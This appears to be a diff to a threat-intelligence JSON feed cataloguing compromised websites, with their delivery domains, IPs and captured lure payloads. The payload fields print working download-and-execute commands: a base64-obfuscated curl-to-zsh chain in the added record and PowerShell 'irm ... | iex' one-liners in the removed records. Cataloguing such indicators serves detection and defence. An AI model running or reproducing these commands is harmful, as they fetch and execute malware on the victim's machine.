@@ -1,5 +1,25 @@
 [
   {
+    "UrlDomain": "tynordesigner.free.nf",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "185.27.134.149"
+    ],
+    "Related": [
+      {
+        "Value": "https://cloflare-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29947145",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "_ba86=52ed46;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8wMGNjMWY3ZmVkODM4ZmI2MTVmMDBjZTdmZWUyNGIyOTg4MDg2NTlhNTYxNWI1ZjJmOWZhMWQzYmU3ZmQ0N2Y5Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxg9jdky02g90omlqiolh1ub",
+    "ScannedAt": "2026-12-09T15:08:26.464000+00:00"
+  },
+  {
     "UrlDomain": "nosaraanimalcare.org",
     "DeliveryUrl": [
       "cloflare-codes.beer"
@@ -4109,82 +4129,5 @@
     ],
     "ReportId": "cmx6bdjf70bi80omldzeyy6yo",
     "ScannedAt": "2026-12-02T16:02:11.534000+00:00"
-  },
-  {
-    "UrlDomain": "alexiayourpalmbeachrealtor.com",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "132.148.217.151"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx6a80qj0be40omluvbnozja",
-    "ScannedAt": "2026-12-02T15:29:54.409000+00:00"
-  },
-  {
-    "UrlDomain": "whitedoorstudio.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
-    ],
-    "IP": [
-      "95.142.78.113"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
-    ],
-    "ReportId": "cmx69bmwg0b1n0omlgc5bu5ue",
-    "ScannedAt": "2026-12-02T15:04:43.504000+00:00"
-  },
-  {
-    "UrlDomain": "fifthrock.in",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "92.249.46.81"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx699vbc0ay90oml3g7qsnck",
-    "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
   }
 ]
